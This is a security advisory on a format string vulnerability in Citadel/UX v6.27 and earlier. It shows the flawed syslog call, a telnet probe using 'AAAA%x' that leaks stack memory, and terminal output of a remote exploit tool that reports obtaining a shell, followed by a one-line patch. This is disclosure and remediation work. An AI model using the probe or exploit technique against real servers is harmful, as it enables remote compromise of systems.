@@ -1,0 +1,79 @@
+JOURNAL: Advisory
+TITULO: 09 - Citadel/UX <= v6.27 and prior Format String Vulnerability • Neperos
+URL: https://www.neperos.com/article/rn4w1731a6b07a9b
+AUTOR: eZine
+PUBLICADO: 
+
+==============================================================================
+---------- sysdep.c ----------
+108: void lprintf(enum LogLevel loglevel, const char *format, ...) {
+109:         va_list arg_ptr;
+110:         char buf[SIZ];
+111:
+112:         va_start(arg_ptr, format);
+113:         vsnprintf(buf, sizeof(buf), format, arg_ptr);
+114:         va_end(arg_ptr);
+115:
+116:         if (syslog_facility >= 0) {
+117:                 if (loglevel <= verbosity) {
+118:                         /* Hackery -IO */
+119:                         if (CC && CC->cs_pid) {
+120:                                 memmove(buf + 6, buf, sizeof(buf) - 6);
+121:                                 snprintf(buf, 6, "[%3d]", CC->cs_pid);
+122:                                 buf[5] = ' ';
+123:                         }
+124:                         syslog(loglevel, buf); // <-- the format bug
+125:                 }
+126:         }
+---------- sysdep.c ----------
+coki@nosystem:~/audit$ telnet localhost 504
+Trying 127.0.0.1...
+Connected to localhost.
+Escape character is '^]'.
+200 nosystem Citadel server ready.
+AAAA%x
+530 Unrecognized or unsupported command.
+quit
+200 Goodbye.
+Connection closed by foreign host.
+coki@nosystem:~/audit$
+coki@nosystem:~/audit$ tail -n 5 /var/log/messages
+Dec 12 11:08:18 nosystem citadel[1305]: Database log file cull ended.
+Dec 12 11:08:19 nosystem citadel[1303]: [  1] Session started.
+Dec 12 11:08:33 nosystem citadel[1303]: [  1] Citadel: AAAA8090fe0
+Dec 12 11:08:35 nosystem citadel[1303]: [  1] Citadel: quit
+Dec 12 11:08:35 nosystem citadel[1303]: [  1] Session ended.
+coki@nosystem:~/audit$
+coki@servidor:~$ make citadel_fsexp
+coki@nosystem:~/audit$ ./citadel_fsexp -h localhost -t0
+
+ Citadel/UX v6.27 remote format string exploit
+ by CoKi <coki@nosystem.com.ar>
+
+ [*] host                       : localhost
+ [*] system                     : Slackware Linux 10.0
+ [*] syslog GOT address         : 0x0809e9e8
+ [*] RET address                : 0xbfffd5fa
+
+ [+] verifying host...          OK
+ [+] conecting...               OK
+ [+] building evil buffer...    OK
+ [+] sending evil buffer...     OK
+
+ [+] waiting for shell...
+ [+] connecting to shell...     OK
+
+ [!] you have a shell :)
+The patch is included here:
+
+--- sysdep.c    2004-11-03 17:19:00.000000000 -0300
++++ sysdep.c    2004-12-12 13:14:12.000000000 -0300
+@@ -121,7 +121,7 @@
+                                snprintf(buf, 6, "[%3d]", CC->cs_pid);
+                                buf[5] = ' ';
+                        }
+-                       syslog(loglevel, buf);
++                       syslog(loglevel, "%s", buf);
+                }
+        }
+        else if (loglevel <= verbosity) {
